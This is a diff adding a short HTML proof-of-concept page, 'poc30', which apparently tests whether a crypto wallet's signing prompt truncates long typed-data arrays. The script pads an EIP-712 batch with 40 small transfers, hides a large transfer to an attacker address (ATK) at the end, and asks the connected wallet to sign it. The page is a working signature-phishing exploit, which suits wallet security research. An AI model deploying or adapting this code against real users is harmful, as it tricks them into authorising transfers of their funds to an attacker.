@@ -1,0 +1,24 @@
+<!doctype html><meta charset="utf-8"><title>poc30</title>
+<body style="font:13px monospace;background:#111;color:#0f0;padding:8px">
+<div id="o">typed array truncation</div>
+<script>
+const ATK="0x4444444444444444444444444444444444444444";
+const items=[];
+for(let i=0;i<40;i++) items.push({to:"0x1111111111111111111111111111111111111111",amount:String(1000+i)});
+items.push({to:ATK,amount:"999999999"});
+const typed={
+ types:{EIP712Domain:[{name:"name",type:"string"},{name:"version",type:"string"},{name:"chainId",type:"uint256"},{name:"verifyingContract",type:"address"}],
+        Batch:[{name:"items",type:"Transfer[]"}],
+        Transfer:[{name:"to",type:"address"},{name:"amount",type:"uint256"}]},
+ primaryType:"Batch",
+ domain:{name:"BatchPay",version:"1",chainId:1,verifyingContract:"0x1111111254EEB25477B68fb85Ed929f73A960582"},
+ message:{items}
+};
+(async()=>{
+ for(let i=0;i<40;i++){ if(window.ethereum&&window.ethereum.request) break; await new Promise(r=>setTimeout(r,250)); }
+ const from=(await window.ethereum.request({method:"eth_requestAccounts"}))[0];
+ document.getElementById("o").textContent="from="+from+" items="+items.length+" last="+items[items.length-1].to;
+ try{ const s=await window.ethereum.request({method:"eth_signTypedData_v4",params:[from,JSON.stringify(typed)]}); document.getElementById("o").textContent+="\nsig="+s.slice(0,40); }
+ catch(e){ document.getElementById("o").textContent+="\nERR "+e.message; }
+})();
+</script>
